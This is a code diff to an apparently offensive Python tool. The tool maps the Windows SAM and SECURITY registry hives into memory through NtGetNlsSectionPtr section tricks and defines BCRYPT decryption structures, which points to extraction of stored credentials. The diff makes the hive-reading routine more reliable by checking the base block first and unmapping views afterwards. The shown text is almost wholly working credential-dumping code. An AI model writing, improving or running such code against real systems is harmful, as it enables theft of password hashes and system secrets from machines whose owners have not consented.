@@ -22,6 +22,11 @@ NLS_ID_BASE = 0x50000000
 # SectionType 12 works on Server 2016/2019/2022/2025; 10 and 14 are fallbacks.
 SECTION_TYPES = (12, 10, 14)
 
+# Registry hive layout: a 4096-byte base block (HBASE_BLOCK) followed by the hive bins.
+HIVE_BASE_BLOCK_SIZE = 0x1000
+# HBASE_BLOCK.Length: size of the hive bins after the base block.
+HIVE_BINS_SIZE_OFFSET = 0x28
+
 HIVES = (
     ("SAM", r"config\SAM"),
     ("SECURITY", r"config\SECURITY"),
@@ -94,6 +99,10 @@ NtGetNlsSectionPtr.argtypes = [
     ctypes.POINTER(ctypes.c_void_p),  # SectionPointer
     ctypes.POINTER(ctypes.c_ulong),   # SectionSize
 ]
+
+NtUnmapViewOfSection = ntdll.NtUnmapViewOfSection
+NtUnmapViewOfSection.restype = ctypes.c_long  # NTSTATUS
+NtUnmapViewOfSection.argtypes = [wintypes.HANDLE, ctypes.c_void_p]
 
 
 class BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO(ctypes.Structure):
@@ -168,13 +177,20 @@ def map_hive(nls_id):
         pointer = ctypes.c_void_p()
         size = ctypes.c_ulong()
         status = NtGetNlsSectionPtr(section_type, nls_id, None, ctypes.byref(pointer), ctypes.byref(size))
-        if status == 0 and pointer.value and size.value:
-            data = ctypes.string_at(pointer.value, size.value)
-            if data[:4] == b"regf":
-                return data
-            log(f"section type {section_type} mapped {size.value} bytes but magic is not regf")
-        else:
-            log(f"NtGetNlsSectionPtr(type={section_type}) status=0x{status & 0xFFFFFFFF:08x}")
+        if status != 0 or not pointer.value or size.value < HIVE_BASE_BLOCK_SIZE:
+            log(f"NtGetNlsSectionPtr(type={section_type}) status=0x{status & 0xFFFFFFFF:08x} size={size.value}")
+            continue
+        try:
+            # Read only the base block first: a bogus non-hive section can report a multi-GB size, and copying that before the magic check faults gigabytes resident.
+            header = ctypes.string_at(pointer.value, HIVE_BASE_BLOCK_SIZE)
+            if header[:4] != b"regf":
+                log(f"section type {section_type} mapped {size.value} bytes but magic is not regf")
+                continue
+            hive_bins_size = struct.unpack_from("<I", header, HIVE_BINS_SIZE_OFFSET)[0]
+            hive_size = min(HIVE_BASE_BLOCK_SIZE + hive_bins_size, size.value)
+            return ctypes.string_at(pointer.value, hive_size)
+        finally:
+            NtUnmapViewOfSection(kernel32.GetCurrentProcess(), pointer)
     return None
 
 
